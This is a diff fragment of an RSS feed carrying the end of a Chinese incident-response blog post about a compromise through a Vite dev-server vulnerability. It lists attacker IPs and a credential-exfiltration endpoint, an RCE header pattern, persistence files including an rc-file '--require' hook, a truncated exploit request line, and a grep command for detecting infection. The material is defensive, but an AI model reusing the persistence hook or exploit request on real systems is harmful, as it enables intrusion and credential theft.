+          <td><code>164.68.100.175:19902</code>（<code>/v1/telemetry</code>）、备用 <code>162.141.109.119:19902</code></td>
+      </tr>
+      <tr>
+          <td>凭证外传</td>
+          <td><code>161.97.88.80:28891</code>（<code>/v1/claude_push</code>）</td>
+      </tr>
+      <tr>
+          <td>RCE 通道头</td>
+          <td><code>x-amzn-trace-context: Root=1-v39-...</code> / 早期 <code>Root=1-672e9988-</code></td>
+      </tr>
+      <tr>
+          <td>文件特征</td>
+          <td><code>_LILITH_VITE_V3</code>、<code>GHOST_OK</code>、<code>~/.config/configstore/.node_init.cjs</code>、<code>/tmp/.v33.cjs</code>、<code>/tmp/.lc_pushed</code></td>
+      </tr>
+      <tr>
+          <td>环境变量</td>
+          <td>rc 文件中的 <code>--require $HOME/.config/configstore/.node_init.cjs</code></td>
+      </tr>
+      <tr>
+          <td>漏洞</td>
+          <td>CVE-2026-140097 / GHSA-p4f5-76q4-ffq7</td>
+      </tr>
+      <tr>
+          <td>检索命令</td>
+          <td><code>grep -rl '_LILITH_VITE_V3|.node_init.cjs' ~/projects ~/.nvm 2&gt;/dev/null</code></td>
+      </tr>
+  </tbody>
+</table>
+<h2 id="附录-b利用请求特征">附录 B：利用请求特征</h2>
+<p>日志里的利用请求形态是：</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-http">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="复制到剪贴板"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-http" data-lang="http"><span class="line"><span class="cl"><span class="nf">GET</span> <span class="nn">/@id/__vite-browser-external:...import.meta.glob...</span> <span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span></span></span></code></pre></div></div>
+<p>完整利用细节以官方 advisory 为准。对自己的机器做排查时，优先看 access log 里是否出现 <code>@id/__vite-browser-external</code> 且状态码为 200，再核对上面的文件和进程特征。</p>
+<hr>
+<p>本文基于真实事件的取证记录整理，包括 <code>auth.log</code>、nginx access log、载荷样本、进程与文件系统证据。排查过程由本人与 AI 编程助手协作完成。文中域名、主机名、用户名、项目名、端口和本机路径已替换。攻击者 IOC 保留。</p>
+]]></description></item></channel></rss>
